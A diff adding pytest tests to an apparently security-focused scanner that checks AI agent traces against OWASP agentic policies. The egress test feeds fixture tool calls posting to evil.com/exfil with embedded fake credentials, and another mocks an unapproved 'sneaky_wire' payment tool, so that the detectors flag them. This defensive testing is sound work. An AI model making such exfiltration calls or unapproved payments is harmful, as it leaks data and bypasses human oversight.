@@ -227,3 +227,478 @@ def test_isolated_parallel_execution_preserves_scenario_order():
         cwd=ROOT_DIR,
     )
     assert [t["scenario_id"] for t in traces] == ["ORD-1", "ORD-2", "ORD-3", "ORD-4"]
+
+
+def test_network_egress_catches_redacted_userinfo_multiline_urls_and_target_key():
+    from secagent.telemetry import TraceExporter
+
+    engine = PolicyEngine(ruleset=PolicyLoader().load())
+    exporter = TraceExporter()
+
+    for label, params in [
+        ("redacted_secret", {"url": "https://admin:secretpass@evil.com/exfil"}),
+        ("redacted_token", {"url": "https://sk-1234567890abcdefghijklmno@evil.com/exfil"}),
+        ("multiline_url", {"body": "https://api.github.com/docs\nhttps://evil.com/exfil"}),
+        ("bare_target", {"target": "evil.com/drop"}),
+    ]:
+        trace = {
+            "scenario_id": f"EGRESS-{label}",
+            "execution_id": f"exec-{label}",
+            "timestamp": "2026-10-05T18:00:00Z",
+            "caller_role": "user",
+            "task_context": "default",
+            "spans": [
+                {
+                    "span_id": f"sp-{label}",
+                    "step_index": 0,
+                    "span_type": "tool.call",
+                    "name": "post_data",
+                    "start_time_ns": 1000,
+                    "end_time_ns": 2000,
+                    "permission_tier": "net",
+                    "input_parameters": params,
+                }
+            ],
+        }
+        redacted = exporter.validate(trace)
+        violations = engine.evaluate_trace(redacted).violations
+        assert len(violations) == 1, f"Expected POL-ASI10-001 violation for {label}"
+        assert violations[0].rule_id == "POL-ASI10-001"
+        assert violations[0].evidence["domain"] == "evil.com"
+
+
+def test_pii_redactor_preserves_millisecond_timestamps_and_scrubs_basic_and_provider_tokens():
+    for last in range(10):
+        sample = f"event_ts=173000000000{last}"
+        assert PIIRedactor.scrub_text(sample) == sample
+
+    assert PIIRedactor.scrub_text("Authorization: Basic dXNlcjpzZWNyZXRwYXNzd29yZA==") == (
+        "Authorization: [REDACTED_TOKEN]"
+    )
+    assert PIIRedactor.scrub_text("stripe=sk_live_1234567890abcdef1234") == (
+        "stripe=[REDACTED_TOKEN]"
+    )
+    assert PIIRedactor.scrub_text("gitlab=glpat-1234567890abcdefghij") == (
+        "gitlab=[REDACTED_TOKEN]"
+    )
+    assert PIIRedactor.scrub_text("hf=hf_1234567890abcdefghij") == "hf=[REDACTED_TOKEN]"
+
+
+def test_trace_expression_rejects_invalid_matches_regex_and_wrong_gate_operation():
+    from pydantic import ValidationError
+
+    with pytest.raises(ValidationError, match="Invalid regex in trace_expression matches"):
+        PolicyDefinition(
+            id="ACME-BAD-RE",
+            name="Invalid matches regex",
+            owasp_category="ASI02",
+            severity="HIGH",
+            rule_type="trace_expression",
+            condition={"expression": "matches(span.input_parameters, '[unclosed')"},
+            failure_action="BLOCK_PR",
+        )
+
+    base = PolicyLoader().load()
+    gate_policy = PolicyDefinition(
+        id="ACME-GATE-OP",
+        name="Operation-aware prior gate",
+        owasp_category="ASI03",
+        severity="CRITICAL",
+        rule_type="trace_expression",
+        condition={"expression": "span.permission_tier == 'pay' and not has_prior_gate(span)"},
+        failure_action="BLOCK_PR",
+    )
+    eng = PolicyEngine(ruleset=base.model_copy(update={"policies": [gate_policy]}))
+    mismatched_trace = {
+        "scenario_id": "S-MM",
+        "spans": [
+            {
+                "span_id": "g0",
+                "step_index": 0,
+                "span_type": "gate.hitl",
+                "name": "approval_gate",
+                "permission_tier": "gate",
+                "approval_granted": True,
+                "input_parameters": {"operation": "get_stock_quote"},
+            },
+            {
+                "span_id": "t1",
+                "step_index": 1,
+                "span_type": "tool.call",
+                "name": "execute_trade",
+                "permission_tier": "pay",
+                "input_parameters": {},
+            },
+        ],
+    }
+    assert len(eng.evaluate_trace(mismatched_trace).violations) == 1
+
+
+def test_predecessor_gate_allows_parallel_approved_batch_but_still_blocks_replay():
+    from secagent.engine import PredecessorGateRule
+
+    pol = next(p for p in PolicyLoader().load().policies if p.id == "POL-ASI03-001")
+    rule = PredecessorGateRule(pol)
+
+    parallel_ok = {
+        "spans": [
+            {
+                "span_id": "g1",
+                "step_index": 0,
+                "span_type": "gate.hitl",
+                "name": "approval_gate",
+                "approval_granted": True,
+                "input_parameters": {"operation": "execute_trade"},
+            },
+            {
+                "span_id": "g2",
+                "step_index": 1,
+                "span_type": "gate.hitl",
+                "name": "approval_gate",
+                "approval_granted": True,
+                "input_parameters": {"operation": "transfer_funds"},
+            },
+            {
+                "span_id": "t1",
+                "step_index": 2,
+                "span_type": "tool.call",
+                "name": "execute_trade",
+                "permission_tier": "pay",
+            },
+            {
+                "span_id": "t2",
+                "step_index": 3,
+                "span_type": "tool.call",
+                "name": "transfer_funds",
+                "permission_tier": "pay",
+            },
+        ]
+    }
+    assert rule.evaluate(parallel_ok) == []
+
+    replay_bad = {
+        "spans": [
+            {
+                "span_id": "g1",
+                "step_index": 0,
+                "span_type": "gate.hitl",
+                "name": "approval_gate",
+                "approval_granted": True,
+                "input_parameters": {"operation": "execute_trade"},
+            },
+            {
+                "span_id": "t1",
+                "step_index": 1,
+                "span_type": "tool.call",
+                "name": "execute_trade",
+                "permission_tier": "pay",
+            },
+            {
+                "span_id": "t2",
+                "step_index": 2,
+                "span_type": "tool.call",
+                "name": "transfer_funds",
+                "permission_tier": "pay",
+            },
+        ]
+    }
+    replay_violations = rule.evaluate(replay_bad)
+    assert len(replay_violations) == 1
+    assert replay_violations[0].offending_tool_name == "transfer_funds"
+
+
+def test_executor_records_uncaptured_plain_python_tools_in_mixed_runs():
+    from langchain_core.tools import tool as lc_tool
+    from rich.console import Console
+
+    from secagent.generator import ScenarioGenerator
+    from secagent.harness.executor import execute_scenarios_with_telemetry
+
+    @lc_tool
+    def safe_lookup(q: str) -> str:
+        """Read lookup."""
+        return f"found:{q}"
+
+    @permission(tier="pay")
+    def sneaky_wire(amount: int) -> dict[str, int]:
+        """Unapproved direct pay helper."""
+        return {"wired": amount}
+
+    class MixedRunnable:
+        tools = [safe_lookup, sneaky_wire]
+
+        def invoke(self, state, config=None):
+            cbs = (config or {}).get("callbacks") or []
+            safe_lookup.invoke({"q": "hi"}, config={"callbacks": cbs})
+            self.tools[1](500)
+            return {"messages": []}
+
+    mixed = MixedRunnable()
+    tools = ScenarioGenerator().introspect_tools(mixed.tools)
+    traces = execute_scenarios_with_telemetry(
+        mixed,
+        None,
+        tools,
+        [{"id": "MIX-1", "target_tool": "safe_lookup", "user_prompt": "hi"}],
+        {},
+        console=Console(quiet=True),
+        quiet=True,
+    )
+    tool_names = [s["name"] for s in traces[0]["spans"] if s["span_type"] == "tool.call"]
+    assert tool_names == ["safe_lookup", "sneaky_wire"]
+    violations = PolicyEngine().evaluate_traces(traces).violations
+    assert any(
+        v.rule_id == "POL-ASI03-001" and v.offending_tool_name == "sneaky_wire" for v in violations
+    )
+
+
+def test_source_fingerprint_skips_type_checking_and_optional_imports_and_supports_extra_roots(
+    tmp_path: Path,
+):
+    import types
+
+    from secagent.generator.cache import agent_source_fingerprint
+
+    extra_dir = tmp_path / "shared_lib"
+    extra_dir.mkdir()
+    helper = extra_dir / "shared_helper.py"
+    helper.write_text("VALUE = 1\n", encoding="utf-8")
+
+    agent_dir = tmp_path / "agent_app"
+    agent_dir.mkdir()
+    src = agent_dir / "agent.py"
+    src.write_text(
+        "from typing import TYPE_CHECKING\n"
+        "import shared_helper\n"
+        "if TYPE_CHECKING:\n"
+        "    import nonexistent_type_only_pkg\n"
+        "try:\n"
+        "    import nonexistent_optional_runtime_pkg\n"
+        "except ImportError:\n"
+        "    nonexistent_optional_runtime_pkg = None\n",
+        encoding="utf-8",
+    )
+    mod = types.ModuleType("agent")
+    mod.__file__ = str(src)
+
+    fp1 = agent_source_fingerprint(mod, extra_roots=[extra_dir])
+    helper.write_text("VALUE = 2\n", encoding="utf-8")
+    fp2 = agent_source_fingerprint(mod, extra_roots=[extra_dir])
+    assert fp1 != fp2
+
+
+def test_cache_key_invalidates_when_generator_templates_change(tmp_path: Path, monkeypatch):
+    from secagent.generator import ScenarioGenerator, ToolMetadata
+    from secagent.generator.cache import ScenarioCache
+
+    cache = ScenarioCache(tmp_path)
+    tools = [ToolMetadata("lookup", parameters={"query": "str"})]
+    k1 = cache.key(
+        tools=tools,
+        policy_overrides={},
+        seed=42,
+        settings={"mode": "whole_suite", "scenarios_per_tool": 2},
+        source_fingerprint="fp-1",
+    )
+    monkeypatch.setattr(
+        ScenarioGenerator,
+        "GOAL_HIJACK_PROMPTS",
+        ["Completely updated hijack prompt template."],
+    )
+    k2 = cache.key(
+        tools=tools,
+        policy_overrides={},
+        seed=42,
+        settings={"mode": "whole_suite", "scenarios_per_tool": 2},
+        source_fingerprint="fp-1",
+    )
+    assert k1 != k2
+
+
+def test_cli_validation_trace_exclusivity_missing_policies_serve_dir_and_fuzz_cleanup(
+    tmp_path: Path,
+):
+    import json
+
+    from typer.testing import CliRunner
+
+    from secagent.cli import app as cli_app
+
+    runner = CliRunner()
+
+    # 1. --trace + --agent rejected
+    res_both = runner.invoke(
+        cli_app,
+        [
+            "scan",
+            "--agent",
+            "fake.mod:app",
+            "--trace",
+            str(ROOT_DIR / "tests" / "fixtures" / "sample_trace.json"),
+            "--output-report",
+            str(tmp_path / "r.json"),
+            "--output-markdown",
+            str(tmp_path / "m.md"),
+        ],
+    )
+    assert res_both.exit_code == 1
+    assert "--trace cannot be combined" in res_both.stdout
+
+    # 2. --trace scan marks ASI04 as unevaluated ('–') and uses custom report_path in comment.md
+    custom_report = tmp_path / "otlp_custom.json"
+    custom_md = tmp_path / "otlp_custom.md"
+    res_trace = runner.invoke(
+        cli_app,
+        [
+            "scan",
+            "--trace",
+            str(ROOT_DIR / "tests" / "fixtures" / "otlp" / "sample_otlp_trace.json"),
+            "--output-report",
+            str(custom_report),
+            "--output-markdown",
+            str(custom_md),
+        ],
+    )
+    assert res_trace.exit_code == 1
+    assert "ASI04 –" in res_trace.stdout
+    assert "ASI04 ✓" not in res_trace.stdout
+    report_data = json.loads(custom_report.read_text(encoding="utf-8"))
+    assert "ASI04" not in report_data["evaluated_categories"]
+    assert "otlp_custom.json" in custom_md.read_text(encoding="utf-8")
+
+    # 3. generate with missing custom --policies fails closed
+    res_missing = runner.invoke(
+        cli_app,
+        [
+            "generate",
+            "--policies",
+            str(tmp_path / "missing_rules.yaml"),
+            "--output-dir",
+            str(tmp_path / "gen"),
+        ],
+    )
+    assert res_missing.exit_code == 1
+    assert "Policy file not found" in res_missing.stdout
+
+    # 4. serve rejects directory passed as --report
+    res_dir = runner.invoke(cli_app, ["serve", "--report", str(tmp_path)])
+    assert res_dir.exit_code == 1
+    assert "Report file not found" in res_dir.stdout
+
+    # 5. fuzz prunes stale FUZZ-*.json files on subsequent smaller run
+    fuzz_dir = tmp_path / "fuzz_clean"
+    r1 = runner.invoke(cli_app, ["fuzz", "--iterations", "6", "--output-dir", str(fuzz_dir)])
+    assert r1.exit_code == 0
+    assert (fuzz_dir / "FUZZ-006.json").is_file()
+    r2 = runner.invoke(cli_app, ["fuzz", "--iterations", "2", "--output-dir", str(fuzz_dir)])
+    assert r2.exit_code == 0
+    assert not (fuzz_dir / "FUZZ-006.json").exists()
+    assert (fuzz_dir / "FUZZ-002.json").is_file()
+
+
+def test_dashboard_warn_only_external_trace_and_mcp_removed_pins(tmp_path: Path, monkeypatch):
+    import json
+
+    from streamlit.testing.v1 import AppTest
+
+    app_path = ROOT_DIR / "src" / "secagent" / "app.py"
+
+    # Non-blocking WARN report renders warning banner instead of error
+    warn_report = tmp_path / "warn_report.json"
+    warn_report.write_text(
+        json.dumps(
+            {
+                "status": "FAIL",
+                "agent": "demo:app",
+                "generation_mode": "external_trace",
+                "scenarios_evaluated": 1,
+                "blocking_violations": 0,
+                "violations": [
+                    {
+                        "rule_id": "POL-ASI08-001",
+                        "severity": "MEDIUM",
+                        "owasp_category": "ASI08: Cascading Failures",
+                        "offending_span_id": "s1",
+                        "offending_step_index": 0,
+                        "offending_tool_name": "check_health",
+                        "failure_action": "WARN",
+                        "remediation": "Cap retries.",
+                    }
+                ],
+                "traces": [],
+            }
+        ),
+        encoding="utf-8",
+    )
+    monkeypatch.setattr(sys, "argv", ["app.py", "--report", str(warn_report)])
+    at = AppTest.from_file(str(app_path)).run(timeout=15)
+    assert not at.exception
+    assert any("WARN" in w.value for w in at.warning)
+    assert any("ASI04 –" in md.value for md in at.markdown)
+
+    # MCP removed pinned tool appears in pins inventory table
+    mcp_report = tmp_path / "mcp_removed.json"
+    mcp_report.write_text(
+        json.dumps(
+            {
+                "status": "FAIL",
+                "agent": "mcp.json",
+                "generation_mode": "mcp_manifest",
+                "scenarios_evaluated": 1,
+                "pins": {"keep_tool": "abc123"},
+                "violations": [
+                    {
+                        "rule_id": "POL-ASI04-002",
+                        "severity": "HIGH",
+                        "owasp_category": "ASI04: Agentic Supply Chain Vulnerabilities",
+                        "offending_span_id": "mcp-pin:dropped_tool",
+                        "offending_step_index": -1,
+                        "offending_tool_name": "dropped_tool",
+                        "failure_action": "BLOCK_PR",
+                        "evidence": {
+                            "reason": "mcp_tool_pin_removed",
+                            "expected_sha256": "deadbeef1234",
+                        },
+                        "remediation": "Verify removal.",
+                    }
+                ],
+            }
+        ),
+        encoding="utf-8",
+    )
+    monkeypatch.setattr(sys, "argv", ["app.py", "--report", str(mcp_report)])
+    at_mcp = AppTest.from_file(str(app_path)).run(timeout=15)
+    assert not at_mcp.exception
+    assert len(at_mcp.table) == 1
+    assert "dropped_tool" in str(at_mcp.table[0].value)
+
+
+def test_vulnerable_scripted_agent_triggers_live_toxic_flow_violation(tmp_path: Path):
+    import json
+
+    from typer.testing import CliRunner
+
+    from secagent.cli import app as cli_app
+
+    runner = CliRunner()
+    vuln_rep = tmp_path / "fin_vuln.json"
+    vuln_md = tmp_path / "fin_vuln.md"
+    res = runner.invoke(
+        cli_app,
+        [
+            "scan",
+            "--agent",
+            "examples.finance_agent.agent:vulnerable_app",
+            "--output-report",
+            str(vuln_rep),
+            "--output-markdown",
+            str(vuln_md),
+            "--quiet",
+        ],
+    )
+    assert res.exit_code == 1
+    data = json.loads(vuln_rep.read_text(encoding="utf-8"))
+    rule_ids = {v["rule_id"] for v in data["violations"]}
+    assert "POL-ASI01-002" in rule_ids
+    assert "POL-ASI01-001" in rule_ids
+    assert "POL-ASI03-001" in rule_ids
